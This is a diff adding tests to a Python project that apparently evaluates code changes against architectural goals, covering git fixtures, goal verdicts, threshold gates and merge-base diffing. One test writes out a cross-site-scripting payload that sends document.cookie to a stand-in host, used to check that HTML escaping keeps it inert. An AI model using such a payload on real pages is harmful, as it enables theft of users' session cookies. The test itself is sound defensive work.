@@ -33,7 +33,8 @@ REPO_ROOT = Path(__file__).resolve().parent.parent
 
 def _git(cwd: Path, *args: str) -> None:
     subprocess.run(
-        ["git", *args],
+        # Isolate fixtures from the developer's global config (e.g. commit.gpgsign=true).
+        ["git", "-c", "commit.gpgsign=false", "-c", "tag.gpgsign=false", *args],
         cwd=cwd,
         check=True,
         capture_output=True,
@@ -645,6 +646,15 @@ class CancellationService:
     assert not diff_real.goal_evaluation.hollow_stubs_detected
     assert diff_real.goal_evaluation.verdict == GoalVerdict.ACHIEVED
 
+    # A goal with no overlap with the change is MISSING / NOT_ACHIEVED, not PARTIAL just
+    # because some module changed.
+    diff_unrelated, _ = run_diff(
+        repo_path=repo_dir, base_ref="main", goal="Add quantum teleportation telemetry dashboard"
+    )
+    ge = diff_unrelated.goal_evaluation
+    assert [r.status for r in ge.requirements] == ["MISSING"]
+    assert ge.verdict == GoalVerdict.NOT_ACHIEVED
+
 
 def test_compile_diagram_cli_command_and_no_key_guard(
     tmp_path: Path, monkeypatch: pytest.MonkeyPatch
@@ -784,3 +794,76 @@ def test_zero_legacy_terminology_in_codebase_skills_and_docs() -> None:
                 offenders.append(f"{rel} contains '{term}'")
 
     assert not offenders, f"Disallowed legacy terms found: {offenders}"
+
+
+def test_inline_handler_args_cannot_break_out_of_js_string():
+    import html as html_mod
+    import json
+
+    from varuna.emitters.diff_html_emitter import _js_arg
+
+    payload = "x');fetch('//evil?'+document.cookie);('.py"
+    encoded = _js_arg(payload)
+    # No raw quote may close the double-quoted attribute.
+    assert '"' not in encoded
+    # After the browser decodes the attribute, the JS sees one valid string literal.
+    decoded = html_mod.unescape(encoded)
+    assert json.loads(decoded) == payload
+
+
+@pytest.mark.parametrize(
+    ("verdict", "gate", "threshold", "expected"),
+    [
+        # A gate rule (e.g. a new module cycle) can force CRITICAL_VIOLATION while the score stays ALIGNED.
+        ("ALIGNED", "CRITICAL_VIOLATION", "deviated", True),
+        ("ALIGNED", "CRITICAL_VIOLATION", "drifting", True),
+        ("ALIGNED", "NEW_DEVIATION", "deviated", False),
+        ("ALIGNED", "NEW_DEVIATION", "drifting", True),
+        ("DRIFTING", "NEW_DEVIATION", "deviated", False),
+        ("DEVIATED", "CRITICAL_VIOLATION", "deviated", True),
+        ("ALIGNED", "PASS", "drifting", False),
+        ("DEVIATED", "CRITICAL_VIOLATION", "none", False),
+    ],
+)
+def test_fail_on_threshold_respects_fitness_gate(verdict, gate, threshold, expected):
+    from varuna.models.diff_schema import (
+        AlignmentReport,
+        AlignmentVerdict,
+        FailOnThreshold,
+        FitnessGateStatus,
+    )
+
+    report = AlignmentReport(
+        verdict=AlignmentVerdict(verdict), fitness_gate=FitnessGateStatus(gate)
+    )
+    assert report.breaches(FailOnThreshold(threshold)) is expected
+
+
+def test_explicit_base_diffs_from_merge_base_not_base_tip(tmp_path: Path):
+    from varuna.diff.git_loader import resolve_changeset_refs
+
+    repo = tmp_path / "repo"
+    repo.mkdir()
+    _git(repo, "init", "-b", "main")
+    _git(repo, "config", "user.email", "architect@example.com")
+    _git(repo, "config", "user.name", "Varuna Test")
+    (repo / "core.py").write_text("X = 1\n", encoding="utf-8")
+    _git(repo, "add", "-A")
+    _git(repo, "commit", "-m", "base")
+    _git(repo, "checkout", "-b", "feature")
+    (repo / "feature_mod.py").write_text("Y = 2\n", encoding="utf-8")
+    _git(repo, "add", "-A")
+    _git(repo, "commit", "-m", "feature work")
+    # main moves on after the branch was cut
+    _git(repo, "checkout", "main")
+    (repo / "main_only.py").write_text("Z = 3\n", encoding="utf-8")
+    _git(repo, "add", "-A")
+    _git(repo, "commit", "-m", "unrelated main work")
+    _git(repo, "checkout", "feature")
+
+    for head in ("feature", None):  # explicit head ref, and live working tree
+        cs = resolve_changeset_refs(repo, base_ref="main", head_ref=head)
+        paths = {f.path for f in cs.files_changed}
+        assert "feature_mod.py" in paths
+        assert "main_only.py" not in paths, f"head={head}: main's later commit shown as reverted"
+        assert [c.subject for c in cs.commits] == ["feature work"]
